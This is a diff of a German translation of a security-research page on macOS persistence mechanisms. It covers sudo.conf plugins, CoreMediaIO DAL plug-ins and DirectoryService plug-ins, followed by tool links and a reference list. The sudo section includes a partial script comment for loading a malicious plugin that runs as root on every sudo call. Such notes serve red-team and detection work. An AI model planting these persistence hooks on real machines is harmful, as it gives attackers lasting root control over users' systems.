-- **`/etc/sudo.conf`** — `Plugin`-Zeilen laden Shared Objects aus **`/usr/libexec/sudo/`** (oder einem absoluten Pfad). Die Datei existiert standardmäßig nicht (sudo verwendet eine integrierte Policy), daher ist ihre Erstellung ein unkomplizierter Hook.
+- **`/etc/sudo.conf`** — `Plugin`-Zeilen laden Shared Objects aus **`/usr/libexec/sudo/`** (oder über einen absoluten Pfad). Die Datei ist standardmäßig nicht vorhanden (sudo verwendet eine integrierte Policy); sie anzulegen bietet daher einen sauberen Hook.
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="beschreibung--ausnutzung-22"></span><span class="translation-source-anchor" id="description--exploitation-30"></span>Beschreibung und Ausnutzung
 
-`sudo` lädt seine Policy-/Genehmigungs-/Audit-Plugins aus `/etc/sudo.conf`. Da `sudo` setuid-root ist, wird ein bösartiges Shared-Object-Plugin **jedes Mal mit root-Rechten ausgeführt, wenn ein beliebiger Benutzer `sudo` startet** — eine dauerhafte Root-Persistenz, die außerdem jeden sudo-Befehl mitbekommt.<sup>[[51]](#references)</sup> macOS wird mit sudo 1.9.x ausgeliefert, das die Plugin-API unterstützt.
+`sudo` lädt seine Policy-, Approval- und Audit-Plugins aus `/etc/sudo.conf`. Da `sudo` Setuid-Root verwendet, wird ein bösartiges Shared-Object-Plugin **jedes Mal mit Root-Rechten ausgeführt, wenn ein beliebiger Benutzer `sudo` ausführt** — eine dauerhafte Root-Persistenz, die auch jeden sudo-Befehl mitverfolgt.<sup>[[51]](#references)</sup> macOS liefert sudo 1.9.x aus, das die Plugin-API unterstützt.
 
 ```bash
 # As root: load a malicious audit/approval plugin on every sudo
@@ -2610,110 +2610,110 @@ CONF
 # ht_audit.so's constructor / audit_open runs as root on the next `sudo <anything>`
 ```
 
-### CoreMediaIO DAL Plug-Ins
+### CoreMediaIO-DAL-Plug-ins
 
-Writeup: [https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/](https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/)<sup>[[53]](#references)</sup>\
-Minimal example: [https://github.com/johnboiles/coremediaio-dal-minimal-example](https://github.com/johnboiles/coremediaio-dal-minimal-example)<sup>[[54]](#references)</sup>
+Ausführliche Beschreibung: [https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/](https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/)<sup>[[53]](#references)</sup>\
+Minimales Beispiel: [https://github.com/johnboiles/coremediaio-dal-minimal-example](https://github.com/johnboiles/coremediaio-dal-minimal-example)<sup>[[54]](#references)</sup>
 
-- **Veralteter Mechanismus:** Seit macOS 12.3 deprecated. macOS 14.1 und neuer deaktivieren standardmäßig veraltete Video-Plug-ins. Damit dieser Pfad funktioniert, muss ein Benutzer die Unterstützung für veraltete Video-Plug-ins aus der Recovery wiederherstellen; ein beschreibbares Verzeichnis allein reicht nicht aus. [Apples aktuelle Support-Anleitung](https://support.apple.com/en-us/108387).
-- Zum Schreiben in das Plug-in-Verzeichnis sind Root-Rechte erforderlich. Eine Codeausführung hängt davon ab, ob ein kompatibler Client DAL-Plug-ins noch lädt; dies wurde unter macOS 26 nicht zur Laufzeit getestet.
+- **Veralteter Mechanismus:** Seit macOS 12.3 als veraltet eingestuft. macOS 14.1 und spätere Versionen deaktivieren veraltete Video-Plug-ins standardmäßig. Ein Benutzer muss die Unterstützung für veraltete Video-Plug-ins in der Wiederherstellungsumgebung wiederherstellen, bevor dieser Weg funktionieren kann; ein beschreibbares Verzeichnis allein reicht nicht aus. [Aktuelle Support-Hinweise von Apple](https://support.apple.com/en-us/108387).
+- Zum Schreiben in das Plug-in-Verzeichnis sind Root-Rechte erforderlich. Ob Code ausgeführt wird, hängt von einem kompatiblen Client ab, der DAL-Plug-ins noch lädt; dies wurde unter macOS 26 nicht zur Laufzeit getestet.
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="speicherort-43"></span><span class="translation-source-anchor" id="location-45"></span>Speicherort
 
 - **`/Library/CoreMediaIO/Plug-Ins/DAL/*.plugin`**
   - Root-Rechte erforderlich
-  - **Auslöser:** Ein kompatibler Kamera-Client listet Geräte auf, **nachdem die Unterstützung für veraltete Plug-ins wiederhergestellt wurde**. Die Library Validation des Clients kann ein Plug-in eines Drittanbieters blockieren.
+  - **Auslöser:** Ein kompatibler Kamera-Client ermittelt Geräte **nachdem die Unterstützung für veraltete Video-Plug-ins wiederhergestellt wurde**. Die Library Validation des Clients kann ein Plug-in eines Drittanbieters blockieren.
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="beschreibung--ausnutzung-23"></span><span class="translation-source-anchor" id="description--exploitation-31"></span>Beschreibung und Ausnutzung
 
-CoreMediaIO-**DAL**-Plug-ins (Device Abstraction Layer) wurden von einigen Kamera-Apps im selben Prozess geladen. Apples [Präsentation zu Kamera-Extensions](https://developer.apple.com/videos/play/wwdc2022/10022/) sagt ausdrücklich, dass veraltete DAL-Plug-ins **nicht** mit FaceTime, QuickTime Player oder Photo Booth funktionierten und viele andere Clients Library Validation erzwingen. Moderne [Core Media I/O extensions](https://developer.apple.com/documentation/coremediaio) laufen in einem separaten Prozess und verwenden ein eigenes Installations- und Genehmigungsmodell. Die historische In-Process-Technik bedeutet nicht, dass sie einen allgemeinen Camera-TCC-Bypass unter aktuellem macOS ermöglicht.<sup>[[53]](#references)[[54]](#references)</sup>
+CoreMediaIO-**DAL**-Plug-ins (Device Abstraction Layer) wurden von einigen Kameraanwendungen innerhalb ihres Prozesses geladen. Apples [Präsentation zu Kameraerweiterungen](https://developer.apple.com/videos/play/wwdc2022/10022/) besagt ausdrücklich, dass veraltete DAL-Plug-ins **nicht** mit FaceTime, QuickTime Player oder Photo Booth funktionierten und dass viele andere Clients Library Validation durchsetzen. Moderne [Core Media I/O-Erweiterungen](https://developer.apple.com/documentation/coremediaio) laufen außerhalb des Prozesses und haben ein separates Installations- und Genehmigungsmodell. Aus der historischen Technik des Ladens innerhalb des Prozesses lässt sich kein allgemeiner Camera-TCC-Bypass auf aktuellen macOS-Versionen ableiten.<sup>[[53]](#references)[[54]](#references)</sup>
 
-Schreibgeschützte Beobachtung unter macOS 26: `/Library/CoreMediaIO/Plug-Ins/DAL` ist vorhanden und gehört root. Weder die Unterstützung für veraltete Plug-ins noch das Laden durch einen Client wurde verifiziert.
+Schreibgeschützte Beobachtung unter macOS 26: `/Library/CoreMediaIO/Plug-Ins/DAL` existiert und gehört root. Weder die Unterstützung für veraltete Video-Plug-ins noch das Laden durch einen Client wurde überprüft.
 
-### Directory Service Plugins
+### <span class="translation-source-anchor" id="directory-service-plugins"></span>Directory-Service-Plug-ins
 
-Writeup: [https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/](https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/)<sup>[[53]](#references)</sup>
+Ausführliche Beschreibung: [https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/](https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/)<sup>[[53]](#references)</sup>
 
-- **Veralteter, bedingter Mechanismus:** Installation erfordert Root-Rechte sowie ein Plug-in, das tatsächlich konfiguriert und geladen wird. Die Plug-in-API von DirectoryService ist deprecated; prüfe die Open-Directory-Konfiguration des Ziel-Macs, bevor du dies als Boot-Auslöser betrachtest.
+- **Veralteter, bedingter Mechanismus:** Erfordert Root-Rechte für die Installation sowie ein Plug-in, das tatsächlich konfiguriert ist und geladen wird. Die Plug-in-API von DirectoryService ist veraltet; prüfen Sie die Open-Directory-Konfiguration des Ziel-Macs, bevor Sie dies als Auslöser beim Systemstart betrachten.
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="speicherort-44"></span><span class="translation-source-anchor" id="location-46"></span>Speicherort
 
 - **`/Library/DirectoryServices/PlugIns/*.dsplug`**
   - Root-Rechte erforderlich
-  - **Auslöser:** `dspluginhelperd` lädt ein geeignetes, konfiguriertes Plug-in, wenn Open Directory es benötigt. Apples [Anleitung zur Laufzeitumgebung von Plug-ins](https://developer.apple.com/library/archive/documentation/Networking/Conceptual/Open_Dir_Plugin/RuntimeEnviornment/RuntimeEnviornment.html) besagt, dass für den Start nicht konfigurierte Plug-ins unter Umständen verzögert geladen werden, wenn ihr Node geöffnet wird.
+  - **Auslöser:** `dspluginhelperd` lädt ein geeignetes, konfiguriertes Plug-in, wenn Open Directory es benötigt. [Apples Leitfaden zur Plug-in-Laufzeit](https://developer.apple.com/library/archive/documentation/Networking/Conceptual/Open_Dir_Plugin/RuntimeEnviornment/RuntimeEnviornment.html) besagt, dass Plug-ins, die nicht für das Laden beim Systemstart konfiguriert sind, bei Bedarf geladen werden können, wenn ihr Knoten geöffnet wird.
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="beschreibung--ausnutzung-24"></span><span class="translation-source-anchor" id="description--exploitation-32"></span>Beschreibung und Ausnutzung
 
-`dspluginhelperd` unterstützt veraltete DirectoryService-Plug-in-Bundles. Ein bösartiges Plug-in kann einen privilegierten Ausführungspfad bieten, wenn das veraltete Plug-in akzeptiert und aktiviert wird; dieser Pfad unterscheidet sich von PAM- und Authorization Plugins. Dass das Verzeichnis vorhanden ist, beweist nicht, dass ein neu abgelegtes Plug-in beim nächsten Boot ausgeführt wird. Apples lokale Handbücher `dspluginhelperd(8)` und `opendirectoryd(8)` führen unter macOS 26.5 weiterhin den Helper und diesen veralteten Pfad auf.<sup>[[53]](#references)</sup>
+`dspluginhelperd` unterstützt veraltete DirectoryService-Plug-in-Bundles. Ein bösartiges Plug-in kann einen Weg zur privilegierten Codeausführung bieten, sofern das veraltete Plug-in akzeptiert und aktiviert wird; dieser Weg unterscheidet sich von PAM und Authorization Plugins. Die bloße Existenz des Verzeichnisses belegt nicht, dass ein neu geschriebenes Plug-in beim nächsten Systemstart ausgeführt wird. Apples lokale Handbücher zu `dspluginhelperd(8)` und `opendirectoryd(8)` unter macOS 26.5 führen das Hilfsprogramm und diesen veralteten Pfad weiterhin auf.<sup>[[53]](#references)</sup>
 
-Schreibgeschützte Beobachtung unter macOS 26: `/Library/DirectoryServices/PlugIns` und `/usr/libexec/dspluginhelperd` sind vorhanden. Während dieses Tests wurde kein Plug-in installiert, konfiguriert oder geladen.
+Schreibgeschützte Beobachtung unter macOS 26: `/Library/DirectoryServices/PlugIns` und `/usr/libexec/dspluginhelperd` existieren. Bei diesem Test wurde kein Plug-in installiert, konfiguriert oder geladen.
 
-## Persistence-Techniken und Tools
+## <span class="translation-source-anchor" id="persistence-techniken-und-tools"></span><span class="translation-source-anchor" id="persistence-techniques-and-tools"></span>Persistenztechniken und -tools
 
 - [https://github.com/cedowens/Persistent-Swift](https://github.com/cedowens/Persistent-Swift)
 - [https://github.com/D00MFist/PersistentJXA](https://github.com/D00MFist/PersistentJXA)
 
 ## <span class="translation-source-anchor" id="references"></span>Quellen
 
-- [1] [2025, das Jahr des Infostealers](https://www.pentestpartners.com/security-blog/2025-the-year-of-the-infostealer/)
-- [2] [Jenseits der guten alten LaunchAgents – 1 – Shell-Startdateien](https://theevilbit.github.io/beyond/beyond_0001/)
-- [3] [Jenseits der guten alten LaunchAgents – 18 – X11 und XQuartz](https://theevilbit.github.io/beyond/beyond_0018/)
-- [4] [Jenseits der guten alten LaunchAgents – 21 – Erneut geöffnete Apps](https://theevilbit.github.io/beyond/beyond_0021/)
-- [5] [Jenseits der guten alten LaunchAgents – 20 – Terminal-Einstellungen](https://theevilbit.github.io/beyond/beyond_0020/)
-- [6] [Jenseits der guten alten LaunchAgents – 13 – Audio-Plug-ins](https://theevilbit.github.io/beyond/beyond_0013/)
+- [1] [2025, das Jahr der Infostealer](https://www.pentestpartners.com/security-blog/2025-the-year-of-the-infostealer/)
+- [2] [Jenseits der guten alten LaunchAgents - 1 - Shell-Startdateien](https://theevilbit.github.io/beyond/beyond_0001/)
+- [3] [Jenseits der guten alten LaunchAgents - 18 - X11 und XQuartz](https://theevilbit.github.io/beyond/beyond_0018/)
+- [4] [Jenseits der guten alten LaunchAgents - 21 - Erneut geöffnete Anwendungen](https://theevilbit.github.io/beyond/beyond_0021/)
+- [5] [Jenseits der guten alten LaunchAgents - 20 - Terminal-Einstellungen](https://theevilbit.github.io/beyond/beyond_0020/)
+- [6] [Jenseits der guten alten LaunchAgents - 13 - Audio-Plug-ins](https://theevilbit.github.io/beyond/beyond_0013/)
 - [7] [Audio-Unit-Plug-ins (SpecterOps)](https://posts.specterops.io/audio-unit-plug-ins-896d3434a882)
-- [8] [Jenseits der guten alten LaunchAgents – 12 – QuickLook-Plug-ins](https://theevilbit.github.io/beyond/beyond_0012/)
-- [9] [Jenseits der guten alten LaunchAgents – 22 – LoginHook und LogoutHook](https://theevilbit.github.io/beyond/beyond_0022/)
-- [10] [Jenseits der guten alten LaunchAgents – 4 – cron-Jobs](https://theevilbit.github.io/beyond/beyond_0004/)
-- [11] [Jenseits der guten alten LaunchAgents – 2 – iTerm2-Start](https://theevilbit.github.io/beyond/beyond_0002/)
-- [12] [Jenseits der guten alten LaunchAgents – 7 – xbar-Plug-ins](https://theevilbit.github.io/beyond/beyond_0007/)
-- [13] [Jenseits der guten alten LaunchAgents – 8 – Hammerspoon](https://theevilbit.github.io/beyond/beyond_0008/)
-- [14] [Jenseits der guten alten LaunchAgents – 6 – SSHRC](https://theevilbit.github.io/beyond/beyond_0006/)
-- [15] [Jenseits der guten alten LaunchAgents – 3 – Anmeldeobjekte](https://theevilbit.github.io/beyond/beyond_0003/)
-- [16] [Jenseits der guten alten LaunchAgents – 14 – atrun](https://theevilbit.github.io/beyond/beyond_0014/)
-- [17] [Jenseits der guten alten LaunchAgents – 24 – Ordneraktionen](https://theevilbit.github.io/beyond/beyond_0024/)
-- [18] [Ordneraktionen für Persistence unter macOS (SpecterOps)](https://posts.specterops.io/folder-actions-for-persistence-on-macos-8923f222343d)
-- [19] [Jenseits der guten alten LaunchAgents – 27 – Dock-Kurzbefehle](https://theevilbit.github.io/beyond/beyond_0027/)
-- [20] [Jenseits der guten alten LaunchAgents – 17 – Farbwähler](https://theevilbit.github.io/beyond/beyond_0017/)
-- [21] [Jenseits der guten alten LaunchAgents – 26 – Finder-Sync-Plug-ins](https://theevilbit.github.io/beyond/beyond_0026/)
-- [22] [Analyse der Persistence durch „Mac File Opener“ (Objective-See)](https://objective-see.org/blog/blog_0x11.html)
-- [23] [Jenseits der guten alten LaunchAgents – 16 – Bildschirmschoner](https://theevilbit.github.io/beyond/beyond_0016/)
-- [24] [Zugriff sichern: Bildschirmschoner für Persistence unter macOS (SpecterOps)](https://posts.specterops.io/saving-your-access-d562bf5bf90b)
-- [25] [Jenseits der guten alten LaunchAgents – 11 – Spotlight-Importer](https://theevilbit.github.io/beyond/beyond_0011/)
-- [26] [Jenseits der guten alten LaunchAgents – 9 – Einstellungsbereich](https://theevilbit.github.io/beyond/beyond_0009/)
-- [27] [Jenseits der guten alten LaunchAgents – 19 – Periodische Skripte](https://theevilbit.github.io/beyond/beyond_0019/)
-- [28] [Jenseits der guten alten LaunchAgents – 5 – Pluggable Authentication Modules (PAM)](https://theevilbit.github.io/beyond/beyond_0005/)
-- [29] [Jenseits der guten alten LaunchAgents – 28 – Authorization Plugins](https://theevilbit.github.io/beyond/beyond_0028/)
-- [30] [Persistenter Diebstahl von Anmeldedaten mit Authorization Plugins (SpecterOps)](https://posts.specterops.io/persistent-credential-theft-with-authorization-plugins-d17b34719d65)
-- [31] [Jenseits der guten alten LaunchAgents – 30 – Die man-Konfigurationsdatei man.conf](https://theevilbit.github.io/beyond/beyond_0030/)
-- [32] [Jenseits der guten alten LaunchAgents – 25 – Apache2-Module](https://theevilbit.github.io/beyond/beyond_0025/)
-- [33] [Jenseits der guten alten LaunchAgents – 31 – BSM-Audit-Framework](https://theevilbit.github.io/beyond/beyond_0031/)
-- [34] [Jenseits der guten alten LaunchAgents – 23 – emond, der Event-Monitor-Daemon](https://theevilbit.github.io/beyond/beyond_0023/)
-- [35] [Jenseits der guten alten LaunchAgents – 29 – amstoold](https://theevilbit.github.io/beyond/beyond_0029/)
-- [36] [Jenseits der guten alten LaunchAgents – 15 – xsanctl](https://theevilbit.github.io/beyond/beyond_0015/)
-- [37] [Jenseits der guten alten LaunchAgents – 10 – Anwendungsskriptdateien](https://theevilbit.github.io/beyond/beyond_0010/)
-- [38] [Jenseits der guten alten LaunchAgents – 32 – Dock-Kachel-Plug-ins](https://theevilbit.github.io/beyond/beyond_0032/)
-- [39] [Jenseits der guten alten LaunchAgents – 33 – Widgets](https://theevilbit.github.io/beyond/beyond_0033/)
-- [40] [Jenseits der guten alten LaunchAgents – 34 – launchd-Boot-Aufgaben](https://theevilbit.github.io/beyond/beyond_0034/)
-- [41] [Jenseits der guten alten LaunchAgents – 35 – Persistence über NVRAM (apple-trusted-trampoline)](https://theevilbit.github.io/beyond/beyond_0035/)
-- [42] [E-Mail für Persistence unter OS X verwenden (n00py)](https://www.n00py.io/2016/10/using-email-for-persistence-on-os-x/)
-- [43] [Verdächtige Änderung an der Plist einer Apple-Mail-Regel (Elastic)](https://www.elastic.co/guide/en/security/current/suspicious-apple-mail-rule-plist-modification.html)
+- [8] [Jenseits der guten alten LaunchAgents - 12 - QuickLook-Plug-ins](https://theevilbit.github.io/beyond/beyond_0012/)
+- [9] [Jenseits der guten alten LaunchAgents - 22 - LoginHook und LogoutHook](https://theevilbit.github.io/beyond/beyond_0022/)
+- [10] [Jenseits der guten alten LaunchAgents - 4 - Cron-Jobs](https://theevilbit.github.io/beyond/beyond_0004/)
+- [11] [Jenseits der guten alten LaunchAgents - 2 - iTerm2-Start](https://theevilbit.github.io/beyond/beyond_0002/)
+- [12] [Jenseits der guten alten LaunchAgents - 7 - xbar-Plug-ins](https://theevilbit.github.io/beyond/beyond_0007/)
+- [13] [Jenseits der guten alten LaunchAgents - 8 - Hammerspoon](https://theevilbit.github.io/beyond/beyond_0008/)
+- [14] [Jenseits der guten alten LaunchAgents - 6 - SSHRC](https://theevilbit.github.io/beyond/beyond_0006/)
+- [15] [Jenseits der guten alten LaunchAgents - 3 - Anmeldeobjekte](https://theevilbit.github.io/beyond/beyond_0003/)
+- [16] [Jenseits der guten alten LaunchAgents - 14 - atrun](https://theevilbit.github.io/beyond/beyond_0014/)
+- [17] [Jenseits der guten alten LaunchAgents - 24 - Ordneraktionen](https://theevilbit.github.io/beyond/beyond_0024/)
+- [18] [Ordneraktionen für Persistenz unter macOS (SpecterOps)](https://posts.specterops.io/folder-actions-for-persistence-on-macos-8923f222343d)
+- [19] [Jenseits der guten alten LaunchAgents - 27 - Dock-Verknüpfungen](https://theevilbit.github.io/beyond/beyond_0027/)
+- [20] [Jenseits der guten alten LaunchAgents - 17 - Farbwähler](https://theevilbit.github.io/beyond/beyond_0017/)
+- [21] [Jenseits der guten alten LaunchAgents - 26 - Finder-Sync-Plug-ins](https://theevilbit.github.io/beyond/beyond_0026/)
+- [22] [Analyse der Persistenz von „Mac File Opener“ (Objective-See)](https://objective-see.org/blog/blog_0x11.html)
+- [23] [Jenseits der guten alten LaunchAgents - 16 - Bildschirmschoner](https://theevilbit.github.io/beyond/beyond_0016/)
+- [24] [Zugriff sichern: Bildschirmschoner für Persistenz unter macOS (SpecterOps)](https://posts.specterops.io/saving-your-access-d562bf5bf90b)
+- [25] [Jenseits der guten alten LaunchAgents - 11 - Spotlight-Importer](https://theevilbit.github.io/beyond/beyond_0011/)
+- [26] [Jenseits der guten alten LaunchAgents - 9 - Systemeinstellungsfenster](https://theevilbit.github.io/beyond/beyond_0009/)
+- [27] [Jenseits der guten alten LaunchAgents - 19 - Regelmäßig ausgeführte Skripte](https://theevilbit.github.io/beyond/beyond_0019/)
+- [28] [Jenseits der guten alten LaunchAgents - 5 - Pluggable Authentication Modules (PAM)](https://theevilbit.github.io/beyond/beyond_0005/)
+- [29] [Jenseits der guten alten LaunchAgents - 28 - Authorization Plugins](https://theevilbit.github.io/beyond/beyond_0028/)
+- [30] [Dauerhafter Diebstahl von Zugangsdaten mit Authorization Plugins (SpecterOps)](https://posts.specterops.io/persistent-credential-theft-with-authorization-plugins-d17b34719d65)
+- [31] [Jenseits der guten alten LaunchAgents - 30 - Die man-Konfigurationsdatei - man.conf](https://theevilbit.github.io/beyond/beyond_0030/)
+- [32] [Jenseits der guten alten LaunchAgents - 25 - Apache2-Module](https://theevilbit.github.io/beyond/beyond_0025/)
+- [33] [Jenseits der guten alten LaunchAgents - 31 - BSM-Audit-Framework](https://theevilbit.github.io/beyond/beyond_0031/)
+- [34] [Jenseits der guten alten LaunchAgents - 23 - emond, der Event-Monitor-Daemon](https://theevilbit.github.io/beyond/beyond_0023/)
+- [35] [Jenseits der guten alten LaunchAgents - 29 - amstoold](https://theevilbit.github.io/beyond/beyond_0029/)
+- [36] [Jenseits der guten alten LaunchAgents - 15 - xsanctl](https://theevilbit.github.io/beyond/beyond_0015/)
+- [37] [Jenseits der guten alten LaunchAgents - 10 - Anwendungsskriptdateien](https://theevilbit.github.io/beyond/beyond_0010/)
+- [38] [Jenseits der guten alten LaunchAgents - 32 - Dock-Tile-Plug-ins](https://theevilbit.github.io/beyond/beyond_0032/)
+- [39] [Jenseits der guten alten LaunchAgents - 33 - Widgets](https://theevilbit.github.io/beyond/beyond_0033/)
+- [40] [Jenseits der guten alten LaunchAgents - 34 - launchd-Boot-Aufgaben](https://theevilbit.github.io/beyond/beyond_0034/)
+- [41] [Jenseits der guten alten LaunchAgents - 35 - Persistenz über den NVRAM (apple-trusted-trampoline)](https://theevilbit.github.io/beyond/beyond_0035/)
+- [42] [E-Mail für Persistenz unter OS X nutzen (n00py)](https://www.n00py.io/2016/10/using-email-for-persistence-on-os-x/)
+- [43] [Verdächtige Änderung einer Plist-Datei für Apple-Mail-Regeln (Elastic)](https://www.elastic.co/guide/en/security/current/suspicious-apple-mail-rule-plist-modification.html)
 - [44] [Bösartige Profile – eine der größten Bedrohungen für Macs (Jamf)](https://www.jamf.com/blog/malicious-profiles-come/)
-- [45] [The Art of Mac Malware Vol.1 – Kap. 0x2 Persistence (dyld)](https://taomm.org/PDFs/vol1/CH%200x02%20Persistence.pdf)
-- [46] [Analyse von CVE-2024-44243, einem macOS-SIP-Bypass durch Kernel-Extensions (Microsoft)](https://www.microsoft.com/en-us/security/blog/2025/01/13/analyzing-cve-2024-44243-a-macos-system-integrity-protection-bypass-through-kernel-extensions/)
-- [47] [RCE und Exfiltration von API-Tokens durch Claude-Code-Projektdateien (CVE-2025-59536, Check Point)](https://research.checkpoint.com/2026/rce-and-api-token-exfiltration-through-claude-code-project-files-cve-2025-59536/)
-- [48] [Neue Schwachstelle in GitHub Copilot und Cursor – Backdoor über Rules-Datei (Pillar Security)](https://www.pillar.security/blog/new-vulnerability-in-github-copilot-and-cursor-how-hackers-can-weaponize-code-agents)
-- [49] [Chrome – Alternative Installationsmethoden (External Extensions)](https://developer.chrome.com/docs/extensions/how-to/distribute/install-extensions)
+- [45] [Die Kunst der Mac-Malware, Bd. 1 - Kap. 0x2 Persistenz (dyld)](https://taomm.org/PDFs/vol1/CH%200x02%20Persistence.pdf)
+- [46] [Analyse von CVE-2024-44243, einem macOS-SIP-Bypass durch Kernel-Erweiterungen (Microsoft)](https://www.microsoft.com/en-us/security/blog/2025/01/13/analyzing-cve-2024-44243-a-macos-system-integrity-protection-bypass-through-kernel-extensions/)
+- [47] [RCE und Exfiltration von API-Token über Claude-Code-Projektdateien (CVE-2025-59536, Check Point)](https://research.checkpoint.com/2026/rce-and-api-token-exfiltration-through-claude-code-project-files-cve-2025-59536/)
+- [48] [Neue Schwachstelle in GitHub Copilot und Cursor – Hintertür über eine Regeldatei (Pillar Security)](https://www.pillar.security/blog/new-vulnerability-in-github-copilot-and-cursor-how-hackers-can-weaponize-code-agents)
+- [49] [Chrome - Alternative Installationsmethoden (externe Erweiterungen)](https://developer.chrome.com/docs/extensions/how-to/distribute/install-extensions)
 - [50] [ExtensionInstallForcelist in Chrome auf dem Mac entfernen (macsecurity.net)](https://macsecurity.net/view/492-extensioninstallforcelist-chrome-policy-mac)
-- [51] [Sudo-Plug-ins schreiben (sigma-star)](https://blog.sigma-star.io/2025/07/on-writing-sudo-plugins/)
-- [52] [Remote Mac-Exploitation über benutzerdefinierte URL-Schemes (Objective-See)](https://objective-see.org/blog/blog_0x38.html)
-- [53] [Zwei macOS-Persistence-Tricks durch Missbrauch von Plug-ins (codecolorist)](https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/)
-- [54] [CoreMediaIO-DAL-Minimalbeispiel (johnboiles)](https://github.com/johnboiles/coremediaio-dal-minimal-example)
-- [55] [Sploitlight: Analyse einer macOS-TCC-Schwachstelle auf Basis von Spotlight (Microsoft)](https://www.microsoft.com/en-us/security/blog/2025/07/28/sploitlight-analyzing-a-spotlight-based-macos-tcc-vulnerability/)
+- [51] [Über das Schreiben von Sudo-Plug-ins (sigma-star)](https://blog.sigma-star.io/2025/07/on-writing-sudo-plugins/)
+- [52] [Ausnutzung von Macs aus der Ferne über benutzerdefinierte URL-Schemata (Objective-See)](https://objective-see.org/blog/blog_0x38.html)
+- [53] [Zwei macOS-Persistenztricks durch Missbrauch von Plug-ins (codecolorist)](https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/)
+- [54] [Minimales CoreMediaIO-DAL-Beispiel (johnboiles)](https://github.com/johnboiles/coremediaio-dal-minimal-example)
+- [55] [Sploitlight: Analyse einer Spotlight-basierten macOS-TCC-Schwachstelle (Microsoft)](https://www.microsoft.com/en-us/security/blog/2025/07/28/sploitlight-analyzing-a-spotlight-based-macos-tcc-vulnerability/)
 - [56] [Dokumentation des Python-Moduls `site` (.pth / usercustomize / sitecustomize)](https://docs.python.org/3/library/site.html)
-- [57] [Von Spotlight zu Apple Intelligence – Missbrauch eines 0day zum Diebstahl der Daten, die macOS AI antreiben](https://objective-see.org/blog/blog_0x81.html)
-- [58] [PEP 829 – Paket-Startkonfigurationsdateien](https://peps.python.org/pep-0829/)
-- [59] [Python-3.15-Dokumentation zu `site` – Start-Einstiegspunkte](https://docs.python.org/3.15/library/site.html)
-- [60] [autorun-audit – PEP 829 und `.start`-Dateien](https://github.com/ag3ntsc4rn/autorun-audit)
+- [57] [Von Spotlight zu Apple Intelligence – Missbrauch eines 0day zum Diebstahl der Daten, auf denen macOS-KI beruht](https://objective-see.org/blog/blog_0x81.html)
+- [58] [PEP 829 — Konfigurationsdateien für den Paketstart](https://peps.python.org/pep-0829/)
+- [59] [Dokumentation zu Python 3.15 `site` — Einstiegspunkte beim Start](https://docs.python.org/3.15/library/site.html)
+- [60] [autorun-audit — PEP 829 und `.start`-Dateien](https://github.com/ag3ntsc4rn/autorun-audit)
 
 {{#include ../banners/hacktricks-training.md}}
